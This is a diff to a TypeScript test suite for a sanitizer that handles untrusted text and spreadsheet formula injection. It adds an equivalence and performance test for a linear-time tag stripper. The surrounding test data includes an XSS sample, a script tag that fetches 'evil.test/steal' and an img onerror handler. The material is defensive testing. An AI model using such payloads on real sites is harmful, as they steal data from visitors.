@@ -184,6 +184,29 @@ describe("Spreadsheet Formula-Injection Defense & Untrusted Content Sanitizer", 
     expect(csv).toContain(`"'=IMPORTXML`);
   });
 
+  it("strips tags exactly like the patterns it replaced, but in linear time", () => {
+    const previous = (text: string) =>
+      text
+        .replace(/<script[\s\S]*?>[\s\S]*?<\/script>/gi, "")
+        .replace(/<style[\s\S]*?>[\s\S]*?<\/style>/gi, "")
+        .replace(/<[^>]+>/g, "")
+        .trim();
+    // Random mixes of the pieces that matter, from a fixed seed
+    const pieces = ["<", ">", "<script", "</script>", "<SCRIPT>", "<style>", "</Style>", "a", " ", "İ", "/", "<b>", "\n"];
+    let seed = 42;
+    const next = () => (seed = (seed * 1103515245 + 12345) % 2147483648);
+    for (let i = 0; i < 20_000; i++) {
+      const text = Array.from({ length: next() % 14 }, () => pieces[next() % pieces.length]).join("");
+      expect(sanitizeUntrustedText(text)).toBe(previous(text));
+    }
+
+    const started = performance.now();
+    for (const piece of ["<", "<script", "<script>", "<style", "<>"]) {
+      sanitizeUntrustedText(piece.repeat(1_000_000 / piece.length));
+    }
+    expect(performance.now() - started).toBeLessThan(2_000);
+  });
+
   it("strips active HTML/script payloads, blocks prototype pollution keys, and canonicalizes URLs", () => {
     const dirty = `Server Banner <script>fetch('https://evil.test/steal')</script><img src=x onerror="alert(1)"> Nginx`;
     const clean = sanitizeUntrustedText(dirty);
